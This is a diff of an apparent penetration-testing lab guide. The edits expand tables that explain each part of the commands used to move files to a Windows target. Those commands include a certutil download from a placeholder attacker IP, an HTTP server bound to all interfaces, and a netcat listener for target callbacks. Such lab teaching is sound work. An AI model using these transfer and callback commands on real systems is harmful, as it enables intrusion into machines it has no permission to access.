@@ -32,11 +32,14 @@ python3 -m http.server 8000 --bind 0.0.0.0
 | Part | Type | Meaning |
 |---|---|---|
 | `python3` | Command/tool | Starts Python 3. |
-| `-m` | Flag/option | python: runs a module as a script. |
-| `--bind` | Flag/option | Python http.server: sets the local interface/address the server listens on. |
+| `-m` | Flag | Runs a Python module as a script. |
+| `http.server` | Module | Starts Python's basic HTTP file server. |
+| `8000` | Argument/value | TCP port where the HTTP server listens. Change it if this port is already in use. |
+| `--bind` | Flag | Sets the local address/interface where the server listens. |
+| `0.0.0.0` | Argument/value | Listens on all IPv4 interfaces. Use this only when the target needs to reach the server over the lab/VPN network. |
 
 
-This serves files for download; the standard Python HTTP server does not provide an upload endpoint.
+This serves files for download; the standard Python HTTP server does not provide an upload endpoint. Because `0.0.0.0` listens on all IPv4 interfaces, stop the server when the transfer is complete and do not expose it on an untrusted network.
 
 Verify the local server first:
 
@@ -107,14 +110,15 @@ certutil.exe -urlcache -split -f http://__ATTACKER_IP__:8000/__FILE_NAME__ C:\Wi
 
 | Part | Type | Meaning |
 |---|---|---|
-| `certutil.exe` | Command/tool | Windows certificate utility that also supports certain file-download and file-hash operations. |
+| `certutil.exe` | Command/tool | Windows certificate utility that also has URL-cache and file-hashing functions. |
+| `-urlcache` | Command option | Selects certutil's URL-cache operation. With a URL, it can fetch the resource into the local URL cache. |
 | `__ATTACKER_IP__` | Placeholder | Kali/VPN IP address reachable from the target. |
 | `__FILE_NAME__` | Placeholder | Name of the file. |
-| `-split` | Flag/option | certutil: splits a retrieved file into parts where needed. |
-| `-f` | Flag/option | certutil: forces the operation to overwrite an existing cached entry or output where supported. |
+| `-split` | Option | An additional certutil option supported by the URL-cache operation. Check `certutil -URLcache -?` on the target version for its exact behaviour. |
+| `-f` | Option | Forces certutil to fetch the specified URL and update the cache. |
 
 
-Certutil syntax and availability vary by Windows version and policy. Do not interpret a generic completion message as proof that the intended file exists.
+Certutil syntax and availability vary by Windows version and policy. Check `certutil -URLcache -?` on the target version before relying on the options. Do not interpret a generic completion message as proof that the intended file exists.
 
 ## 4. Verify the transfer
 
@@ -133,7 +137,9 @@ certutil.exe -hashfile C:\Windows\Temp\__FILE_NAME__ SHA256
 |---|---|---|
 | `dir` | Command/tool | Lists files and directories. |
 | `__FILE_NAME__` | Placeholder | Name of the file. |
-| `certutil.exe` | Command/tool | Windows certificate utility that also supports certain file-download and file-hash operations. |
+| `certutil.exe` | Command/tool | Windows certificate utility that also has a file-hashing function. |
+| `-hashfile` | Command option | Calculates a cryptographic hash of the file that follows. |
+| `SHA256` | Argument/value | Selects SHA-256 as the hashing algorithm. |
 
 
 On Kali:
@@ -198,6 +204,11 @@ nc -lvnp 4444
 | Part | Type | Meaning |
 |---|---|---|
 | `nc` | Command/tool | Netcat. Opens network connections or listens for incoming connections. |
+| `-l` | Flag | Listens for incoming connections instead of starting an outbound connection. |
+| `-v` | Flag | Displays more connection details. |
+| `-n` | Flag | Skips DNS lookups and uses numeric addresses. |
+| `-p` | Flag | Sets the local port to listen on. |
+| `4444` | Argument/value | TCP port where Netcat waits for a connection. |
 
 
 The target callback address must be the attack-host VPN address reachable from the target, not necessarily the Wi-Fi/LAN address or 127.0.0.1.
